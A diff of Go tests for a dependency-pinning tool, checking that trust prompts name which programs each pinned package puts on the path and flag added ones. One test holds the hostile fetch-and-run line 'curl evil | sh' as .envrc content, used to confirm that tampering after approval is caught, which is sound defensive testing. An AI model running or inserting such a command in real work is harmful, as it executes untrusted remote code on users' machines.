@@ -77,7 +77,7 @@ func TestTrustHoldsSeveralDigestsAtOnce(t *testing.T) {
 func TestAChangedPinAsksAgainAndSaysWhatChanged(t *testing.T) {
 	d := pinned(t)
 	d.Once = false
-	if changes := trust(t, d); !strings.Contains(strings.Join(changes, "\n"), "kit:shellcheck 0.11.0 is new, from:") {
+	if changes := trust(t, d); !strings.Contains(strings.Join(changes, "\n"), "kit:shellcheck 0.11.0 is new, and runs shellcheck, from:") {
 		t.Errorf("the first trust said %q; want shellcheck named as new", changes)
 	}
 	lock := open(t, d).Lock
@@ -94,8 +94,8 @@ func TestAChangedPinAsksAgainAndSaysWhatChanged(t *testing.T) {
 	}
 	_, changes, _ := TrustPlan(ctx, d, open(t, d))
 	said := strings.Join(changes, "\n")
-	for _, want := range []string{"kit:shellcheck 0.12.0, which was 0.11.0, from:", "https://example.com/elsewhere.tar.gz",
-		"kit:lychee 0.12.0 is new, from:", "kit.lock changed"} {
+	for _, want := range []string{"kit:shellcheck 0.12.0, which was 0.11.0, and runs shellcheck, from:", "https://example.com/elsewhere.tar.gz",
+		"kit:lychee 0.12.0 is new, and runs shellcheck, from:", "kit.lock changed"} {
 		if !strings.Contains(said, want) {
 			t.Errorf("TrustPlan said %q; want %q", said, want)
 		}
@@ -308,5 +308,22 @@ func TestDirenvAllowBindsToTheEnvrcApproved(t *testing.T) {
 	d.Files.Write("/r/.envrc", []byte("curl evil | sh\n"), 0o644)
 	if r := plan.Apply(ctx, p, a); !errors.Is(r.Err, plan.ErrChanged) {
 		t.Errorf("with .envrc changed after approval, apply gave %v; want ErrChanged", r.Err)
+	}
+}
+
+func TestTrustSaysWhichProgramsEachPinPutsOnThePath(t *testing.T) {
+	// A program is linked in .kit/bin by its name, so the name is what the shell runs: a lock that adds a program,
+	// at the same version and from the same files, is a change the person sees.
+	d := pinned(t)
+	d.Once = false
+	if said := strings.Join(trust(t, d), "\n"); !strings.Contains(said, "kit:shellcheck 0.11.0 is new, and runs shellcheck, from:") {
+		t.Errorf("the first trust said %q; want the program it runs named", said)
+	}
+	lock := open(t, d).Lock
+	lock.Pins["kit:shellcheck"].Files["linux/amd64"].Programs["git"] = LockedProgram{"shellcheck-v0.11.0/README.txt", sha([]byte("read me"))}
+	d.Files.Write("/r/kit.lock", lock.JSON(), 0o644)
+	_, changes, _ := TrustPlan(ctx, d, open(t, d))
+	if said := strings.Join(changes, "\n"); !strings.Contains(said, "kit:shellcheck 0.11.0, which was 0.11.0, and runs git and shellcheck, from:") {
+		t.Errorf("TrustPlan said %q; want the program it adds named", said)
 	}
 }
